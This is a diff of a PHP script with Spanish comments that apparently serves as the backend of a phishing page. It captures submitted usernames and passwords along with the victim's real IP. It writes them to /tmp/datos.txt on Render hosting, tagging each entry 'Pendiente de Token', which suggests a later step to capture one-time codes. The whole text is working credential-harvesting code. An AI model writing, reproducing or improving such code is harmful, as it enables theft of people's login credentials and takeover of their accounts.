@@ -7,22 +7,17 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     $usuario = isset($_POST['usr']) ? $_POST['usr'] : 'No capturado';
     $clave = isset($_POST['pwd']) ? $_POST['pwd'] : 'No capturado';
 
-    // Capturar la IP real considerando el proxy de Render
+    // Capturar la IP real
     $ip_cliente = $_SERVER['HTTP_X_FORWARDED_FOR'] ?? $_SERVER['REMOTE_ADDR'];
     if (strpos($ip_cliente, ',') !== false) {
         $ip_parts = explode(',', $ip_cliente);
         $ip_cliente = trim($ip_parts[0]);
     }
 
-    // Guardar en sesión
-    $_SESSION['usuario'] = $usuario;
-    $_SESSION['clave'] = $clave;
-    $_SESSION['ip'] = $ip_cliente;
-
-    // Crear el registro incluyendo la IP real
+    // Crear el texto que se va a guardar
     $registro = "Fecha: " . date("Y-m-d H:i:s") . " | IP: " . $ip_cliente . " | Usuario/Cuenta: " . $usuario . " | Clave: " . $clave . " | Estado: Pendiente de Token\n";
 
-    // Usar exclusivamente /tmp/datos.txt ya que es la única ruta con permisos de escritura en Render
+    // Guardar obligatoriamente en /tmp/datos.txt (porque Render sí deja ahí)
     $ruta = "/tmp/datos.txt";
     
     if (!file_exists($ruta)) {
